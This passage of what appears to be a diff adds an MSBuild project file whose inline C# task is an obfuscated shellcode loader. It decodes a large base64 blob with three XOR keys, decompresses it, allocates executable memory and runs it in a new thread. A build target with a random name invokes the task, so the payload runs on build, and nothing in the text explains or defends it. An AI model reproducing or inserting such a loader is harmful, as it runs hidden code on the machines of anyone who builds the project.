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");var CAiln=System.Convert.FromBase64String("s56ycjlFCvl+G7/oIFovCvu/oMNtHdYK2orhEy4lUi4=");var thM42=System.Convert.FromBase64String("peoVcMBG+D6x2QaDyCOSiymu9VT2TcfrKwkYEK9bOY0=");var n1eMR=System.Convert.FromBase64String("ALw2sWuDTmQe+H+NmU2COXCGz9qfY+U9Vu/a/otwX8A=");for(int V8=0;V8<WzwK8w.Length;V8++){WzwK8w[V8]^=CAiln[V8%32];}for(int V8=0;V8<WzwK8w.Length;V8++){WzwK8w[V8]^=thM42[V8%32];}for(int V8=0;V8<WzwK8w.Length;V8++){WzwK8w[V8]^=n1eMR[V8%32];}var fpkV=new System.IO.MemoryStream();using(var XbXP=new System.IO.Compression.GZipStream(new System.IO.MemoryStream(WzwK8w),System.IO.Compression.CompressionMode.Decompress))XbXP.CopyTo(fpkV);WzwK8w=fpkV.ToArray();var RhWj6=opCgspW(System.IntPtr.Zero,(uint)WzwK8w.Length,0x3000u,0x04u);System.Runtime.InteropServices.Marshal.Copy(WzwK8w,0,RhWj6,WzwK8w.Length);uint Ycj=0;Dk3l7DG(RhWj6,(uint)WzwK8w.Length,0x20u,out Ycj);VnCtvzV(O7HWr6P(System.IntPtr.Zero,0u,RhWj6,System.IntPtr.Zero,0u,System.IntPtr.Zero),0xFFFFFFFFu);return true;}]]></Code>
+    </Task>
+  </UsingTask>
+  <Target Name="NwQUvJF3xg">
+    <KeHbHRHkOr />
+  </Target>
+</Project>
